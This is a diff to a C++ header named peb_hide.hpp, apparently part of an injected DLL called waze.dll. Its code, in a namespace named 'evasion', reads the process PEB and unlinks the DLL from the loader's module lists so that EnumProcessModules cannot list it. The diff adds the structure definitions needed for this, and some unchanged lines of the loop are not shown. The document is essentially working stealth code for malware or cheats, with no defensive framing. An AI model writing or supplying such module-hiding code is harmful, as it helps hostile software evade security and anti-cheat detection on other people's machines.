@@ -1,9 +1,40 @@
-// lang: C++17, file: peb_hide.hpp, target: Windows 11 x64, MSVC
+// lang: C++20, file: peb_hide.hpp, target: Windows 11 x64, MSVC
 // desc: Unlink waze.dll from all three PEB Ldr lists to hide from EnumProcessModules
 
 #pragma once
 #include <windows.h>
-#include <winternl.h>
+
+// Full LDR structures — winternl.h only exposes partial definitions
+typedef struct _LDR_DATA_TABLE_ENTRY_FULL {
+    LIST_ENTRY InLoadOrderLinks;
+    LIST_ENTRY InMemoryOrderLinks;
+    LIST_ENTRY InInitializationOrderLinks;
+    PVOID      DllBase;
+    PVOID      EntryPoint;
+    ULONG      SizeOfImage;
+    UNICODE_STRING FullDllName;
+    UNICODE_STRING BaseDllName;
+} LDR_DATA_TABLE_ENTRY_FULL;
+
+typedef struct _PEB_LDR_DATA_FULL {
+    ULONG      Length;
+    BOOLEAN    Initialized;
+    PVOID      SsHandle;
+    LIST_ENTRY InLoadOrderModuleList;
+    LIST_ENTRY InMemoryOrderModuleList;
+    LIST_ENTRY InInitializationOrderModuleList;
+} PEB_LDR_DATA_FULL;
+
+typedef struct _PEB_MINI {
+    BYTE Reserved1[2];
+    BYTE BeingDebugged;
+    BYTE Reserved2[1];
+    PVOID Reserved3[2];
+    PEB_LDR_DATA_FULL* Ldr;
+} PEB_MINI;
+
+// Linker symbol for our own image base
+extern "C" IMAGE_DOS_HEADER __ImageBase;
 
 namespace waze::evasion
 {
@@ -20,8 +51,8 @@ namespace waze::evasion
     inline void hide_from_peb()
     {
         // Get PEB via TEB
-        PPEB peb = reinterpret_cast<PPEB>(__readgsqword(0x60));
-        PPEB_LDR_DATA ldr = peb->Ldr;
+        PEB_MINI* peb = reinterpret_cast<PEB_MINI*>(__readgsqword(0x60));
+        PEB_LDR_DATA_FULL* ldr = peb->Ldr;
 
         // Our own base address
         const PVOID own_base = reinterpret_cast<PVOID>(
@@ -36,7 +67,7 @@ namespace waze::evasion
             auto entry = head->Flink;
             while (entry != head)
             {
-                auto mod = CONTAINING_RECORD(entry, LDR_DATA_TABLE_ENTRY, InLoadOrderLinks);
+                auto mod = CONTAINING_RECORD(entry, LDR_DATA_TABLE_ENTRY_FULL, InLoadOrderLinks);
                 auto next = entry->Flink;
                 if (mod->DllBase == own_base)
                 {
@@ -52,6 +83,3 @@ namespace waze::evasion
         }
     }
 }
-
-// Linker symbol for our own image base
-extern "C" IMAGE_DOS_HEADER __ImageBase;
